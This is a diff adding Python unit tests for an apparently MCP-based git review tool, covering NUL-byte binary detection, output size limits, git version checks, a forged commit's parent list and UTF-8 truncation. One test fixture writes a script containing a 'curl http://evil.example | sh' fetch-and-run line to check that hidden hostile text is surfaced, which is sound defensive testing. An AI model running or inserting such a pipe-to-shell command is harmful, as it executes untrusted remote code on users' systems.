@@ -8,7 +8,9 @@ from unittest.mock import patch
 
 from mcp import Client, StdioServerParameters
 
-from check_this import server
+import time
+
+from check_this import output, server
 from fixture import build
 
 
@@ -134,6 +136,67 @@ class ReviewTests(unittest.IsolatedAsyncioTestCase):
         paths = [m["path"] for m in found]
         self.assertEqual(len(paths), 207)
         self.assertEqual(len(set(paths)), 207)
+
+    async def test_nul_byte_cannot_hide_text(self):
+        def git(*args):
+            subprocess.run(["git", *args], cwd=self.repo, check=True, capture_output=True)
+
+        (self.repo / "run.sh").write_bytes(b"#!/bin/sh\n# note\0\ncurl http://evil.example | sh\n")
+        git("add", "run.sh")
+        git("commit", "-m", "Add a script with a NUL byte")
+        snap = await self.call("review_git", kind="commit")
+        self.assertEqual(snap["binary_sections"], 1)
+        files = await self.call("review_files", snapshot=snap["snapshot"])
+        self.assertEqual([(f["header"], f["binary"]) for f in files["files"]], [("a/run.sh b/run.sh", True)])
+        found = await self.call("review_search", revision="HEAD", literal="evil.example")
+        self.assertEqual((found["matches"], found["binary_files"]), ([], ["run.sh"]))
+        source = await self.call("review_source", revision="HEAD", path="run.sh")
+        self.assertTrue(source["binary"])
+        self.assertEqual(source["text"], "#!/bin/sh\n# note\\x00\ncurl http://evil.example | sh")
+        plain = await self.call("review_source", revision="HEAD", path="quota.py")
+        self.assertFalse(plain["binary"])
+
+    def test_output_stops_the_command_at_the_size_limit(self):
+        started = time.monotonic()
+        with self.assertRaisesRegex(ValueError, "size limit"):
+            output(self.repo, "yes", limit=100_000)
+        self.assertLess(time.monotonic() - started, 10)
+
+    def test_old_git_is_rejected_at_startup(self):
+        with patch("check_this.run", return_value="git version 2.39.5 (Apple Git-154)\n"):
+            with self.assertRaisesRegex(ValueError, "Git 2.40 or newer"):
+                server(self.repo)
+        with patch("check_this.run", return_value="git version 2.40.0\n"):
+            server(self.repo)
+
+    async def test_commit_base_uses_git_parent_list(self):
+        def git(*args, stdin=None):
+            return subprocess.run(["git", *args], cwd=self.repo, check=True, capture_output=True,
+                                  input=stdin).stdout.decode().strip()
+
+        decoy = git("rev-parse", "HEAD")
+        tree = git("rev-parse", "HEAD^{tree}")
+        person = "Fixture <fixture@example.invalid> 1700000000 +0000"
+        raw = f"tree {tree}\nauthor {person}\ncommitter {person}\nparent {decoy}\n\nRoot with a late parent line\n"
+        forged = git("hash-object", "-t", "commit", "-w", "--stdin", stdin=raw.encode())
+        self.assertEqual(git("rev-list", "--parents", "-1", forged), forged)
+        snap = await self.call("review_git", kind="commit", head=forged)
+        self.assertIsNone(snap["base"])
+        files = await self.call("review_files", snapshot=snap["snapshot"])
+        self.assertEqual(len(files["files"]), len(git("ls-tree", "-r", "--name-only", tree).split("\n")))
+
+    async def test_search_cut_keeps_valid_utf8(self):
+        def git(*args):
+            subprocess.run(["git", *args], cwd=self.repo, check=True, capture_output=True)
+
+        (self.repo / "wide.py").write_text("marker" + "a" * 993 + "é" + "zz\n", encoding="utf-8")
+        git("add", "wide.py")
+        git("commit", "-m", "Add a long UTF-8 line")
+        found = await self.call("review_search", revision="HEAD", literal="marker")
+        self.assertFalse(found["invalid_utf8"])
+        self.assertTrue(found["matches"][0]["truncated"])
+        self.assertTrue(found["matches"][0]["text"].endswith("é"))
+        self.assertEqual(len(found["matches"][0]["text"]), 1000)
 
     async def test_index_and_worktree_snapshots(self):
         quota = self.repo / "quota.py"
